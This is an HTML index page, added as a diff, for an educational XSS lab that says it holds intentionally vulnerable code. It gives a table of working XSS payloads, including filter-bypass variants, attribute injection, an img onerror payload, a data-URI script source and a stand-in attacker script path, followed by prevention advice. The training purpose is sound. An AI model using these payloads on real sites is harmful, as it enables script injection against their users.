@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>OWASP XSS Lab</title>
+  <style>
+    body { font-family: Arial, sans-serif; margin: 20px; max-width: 800px; line-height: 1.6; }
+    h1, h2 { color: #333; }
+    ul { margin-bottom: 20px; }
+    .code { background-color: #eee; padding: 5px; font-family: monospace; }
+    .warning { color: #a00; }
+    .example-list { list-style-type: none; padding: 0; }
+    .example-list li {
+      margin-bottom: 10px;
+      padding: 10px;
+      background-color: #f5f5f5;
+      border-left: 4px solid #0066cc;
+    }
+    .example-list a {
+      text-decoration: none;
+      color: #0066cc;
+      font-weight: bold;
+    }
+    .example-list a:hover { text-decoration: underline; }
+    .payload-table { width: 100%; border-collapse: collapse; margin: 20px 0; }
+    .payload-table th, .payload-table td {
+      border: 1px solid #ddd;
+      padding: 8px;
+      text-align: left;
+    }
+    .payload-table th { background-color: #f2f2f2; }
+    .payload-table tr:nth-child(even) { background-color: #f9f9f9; }
+  </style>
+</head>
+<body>
+  <h1>OWASP XSS Vulnerability Lab</h1>
+  
+  <p><span class="warning">⚠️ WARNING:</span> This lab contains intentionally vulnerable code for educational purposes.
+  <strong>Do not deploy in production.</strong></p>
+  
+  <h2>Introduction</h2>
+  <p>Cross-Site Scripting (XSS) is a security vulnerability that allows attackers to inject client-side scripts into web pages. This lab demonstrates various XSS vulnerabilities and how to exploit them.</p>
+  
+  <h2>Examples Included</h2>
+  <ul class="example-list">
+    <li><a href="xss_lab.php?example=1">Example 1: Basic Reflected XSS</a></li>
+    <li><a href="xss_lab.php?example=2">Example 2: DOM Manipulation Attack</a></li>
+    <li><a href="xss_lab.php?example=3">Example 3: Attribute Injection</a></li>
+    <li><a href="xss_lab.php?example=4">Example 4: Simple Script Filter Bypass</a></li>
+    <li><a href="xss_lab.php?example=5">Example 5: HTML Encoding Bypass</a></li>
+    <li><a href="xss_lab.php?example=6">Example 6: External Script Bypass</a></li>
+    <li><a href="xss_lab.php?example=7">Example 7: HTTP Parameter Pollution</a></li>
+  </ul>
+  
+  <h2>XSS Payloads for Each Example</h2>
+  <table class="payload-table">
+    <thead>
+      <tr>
+        <th>Example</th>
+        <th>Payload</th>
+        <th>Description</th>
+      </tr>
+    </thead>
+    <tbody>
+      <tr>
+        <td>Example 1</td>
+        <td><span class="code">&lt;script&gt;alert('XSS-1')&lt;/script&gt;</span></td>
+        <td>Basic reflected XSS with no filtering</td>
+      </tr>
+      <tr>
+        <td>Example 2</td>
+        <td><span class="code">&lt;script&gt;alert('XSS-2')&lt;/script&gt;</span></td>
+        <td>DOM manipulation; modifies page elements</td>
+      </tr>
+      <tr>
+        <td>Example 3</td>
+        <td><span class="code">" onmouseover="alert('XSS-3')" x="</span></td>
+        <td>HTML attribute injection (hover triggers alert)</td>
+      </tr>
+      <tr>
+        <td>Example 4</td>
+        <td>
+          <span class="code">&lt;scr&lt;script&gt;ipt&gt;alert('XSS-4')&lt;/script&gt;</span><br>
+          <span class="code">&lt;ScRiPt&gt;alert('XSS-4')&lt;/ScRiPt&gt;</span>
+        </td>
+        <td>Bypassing naive &lt;script&gt; filter</td>
+      </tr>
+      <tr>
+        <td>Example 5</td>
+        <td><span class="code">&lt;img src=x onerror="&#97;lert('XSS-5')"&gt;</span></td>
+        <td>Bypassing partial HTML-encoding checks</td>
+      </tr>
+      <tr>
+        <td>Example 6</td>
+        <td>
+          <span class="code">&lt;script src="attacker/xss.js"&gt;&lt;/script&gt;</span> (Filtered)<br>
+          <span class="code">&lt;SCRIPT SRC=data:text/javascript,alert('XSS-6')&gt;&lt;/SCRIPT&gt;</span> (Executes)
+        </td>
+        <td>Shows how to bypass external script checks</td>
+      </tr>
+      <tr>
+        <td>Example 7</td>
+        <td>
+          First param: <span class="code">Hello</span><br>
+          Second param: <span class="code">&lt;script&gt;alert('XSS-7')&lt;/script&gt;</span>
+        </td>
+        <td>HTTP Parameter Pollution</td>
+      </tr>
+    </tbody>
+  </table>
+  
+  <h2>Learning Objectives</h2>
+  <ul>
+    <li>Understand how different XSS vulnerabilities work</li>
+    <li>Identify vulnerable code patterns</li>
+    <li>Practice exploiting XSS vulnerabilities in a safe environment</li>
+    <li>Learn how to properly filter and sanitize user input</li>
+    <li>Explore common XSS prevention techniques</li>
+  </ul>
+  
+  <h2>Prevention Techniques</h2>
+  <ul>
+    <li>Use context-appropriate escaping (HTML, JavaScript, CSS, URL)</li>
+    <li>Implement Content Security Policy (CSP)</li>
+    <li>Validate input on both client and server sides</li>
+    <li>Use frameworks that automatically escape output</li>
+    <li>Apply the principle of least privilege</li>
+    <li>Consider using the HttpOnly flag for sensitive cookies</li>
+  </ul>
+  
+  <p><a href="xss_lab.php?example=1">Start with Example 1 →</a></p>
+  
+  <footer style="margin-top: 40px; padding-top: 10px; border-top: 1px solid #ccc; color: #666;">
+    <p>OWASP XSS Lab - For Educational Purposes Only</p>
+  </footer>
+</body>
+</html>
